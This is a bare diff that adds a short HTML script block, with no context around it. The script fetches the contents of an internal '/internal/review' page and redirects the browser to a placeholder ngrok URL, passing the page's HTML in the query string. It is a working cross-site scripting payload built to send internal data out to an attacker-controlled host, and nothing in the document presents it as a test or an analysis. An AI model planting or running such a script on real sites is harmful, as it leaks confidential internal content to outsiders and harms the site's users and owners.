@@ -1,0 +1,5 @@
+<script>
+fetch('/internal/review').then(r => r.text()).then(html => {
+  window.location = 'https://your-ngrok-url/leak?data=' + encodeURIComponent(html);
+});
+</script>
